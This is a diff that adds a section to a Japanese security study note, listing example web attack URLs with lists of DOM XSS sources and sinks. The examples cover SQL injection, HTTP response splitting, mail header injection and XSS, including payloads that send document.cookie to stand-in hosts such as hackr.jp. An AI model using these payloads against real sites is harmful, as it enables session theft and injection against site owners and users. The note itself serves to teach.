@@ -275,6 +275,48 @@ IDS/IPSに関係して使われる場合のシグネチャとは、特定の攻�
 
 <img width="722" height="691" alt="image" src="https://github.com/user-attachments/assets/b5e210bb-79b1-4915-ae5e-d63832936ada" />
 
+- SQLインジェクション
+```http://example.com/search?q=User1```
+```http://example.com/search?q=User1' --```
+
+- HTTPレスポンス分割攻撃
+```http://www.example.com/location.cgi?cat=123%0d%0aContent%2dLength%3a%200%0d%0a%0d%0aHTTP%2f1%2e1%20200%20OK%0d%0aContent%2dType%3a%20text%2fhtml%3b%20charset%3dUTF%2d8%0d%0aContent%2dLength%3a%209999%0d%0a%0d%0a%3cbody%3e%e3%82%ad%e3%83%a3%e3%83%83%e3%82%b7%e3%83%a5%e3%81%95%e3%81%9b%e3%81%9f%e3%81%84%e4%bb%bb%e6%84%8f%e3%81%ae%e3%82%b3%e3%83%b3%e3%83%86%e3%83%b3%e3%83%84%3c%2fbody%3e```
+
+- メールヘッダインジェクション
+```http://example.com/contact.html/from=ueno%40example.com%0D%0ACc:%20admin%40hackr.jp&msg=%E8%84%86%E5%BC%B1%E6%80%A7%E8%A8%BA%E6%96%AD%E3%81%AB%E3%81%A4%E3%81%84%E3%81%A6%E8%B3%AA%E5%95%8F%E3%81%8C%E3%81%82%E3%82%8A%E3%81%BE%E3%81%99%E3%80%82%0D%0A%E2%80%A6&submit=%E9%80%81%E4%BF%A1```
+
+- XSS
+  - XSSによるCookie値の奪取
+```http://sns.example.com/msg.php?q=<script>window.location='http://hacker.jp/?'%2Bdocument.cookie;<script>```
+```http://sns.example.com/msg.php?q=<script>window.location='http://hackr.jp/?'+document.cookie;</script>```
+
+  - 属性値へのXSS
+```http://example.com/login.php?uid=User1```
+```http://example.com/login.php?uid=123%20onmouseover%3dalert(document.cookie)```
+
+  - DOM based XSS
+```http://example.com/url.php#<script>alert(document.cookie)</script>```
+
+- スクリプトの入力場所となる箇所=「ソース（source）」
+  - 代表的なソース
+```location.href```
+```location.search```
+```location.hash```
+```document.cookie```
+```document.referrer```
+```window.name```
+```localStorage```
+```sessionStorage```
+
+- 攻撃コードを入力された結果としてXSSが発生する箇所=「シンク（sink）」
+  - 代表的なシンク
+```document.write```
+```element.innerHTML```
+```eval setTimeout```
+```setInterval```
+```jQuery()```
+```$()```
+```$.html()```
 ---
 
 - Exploit
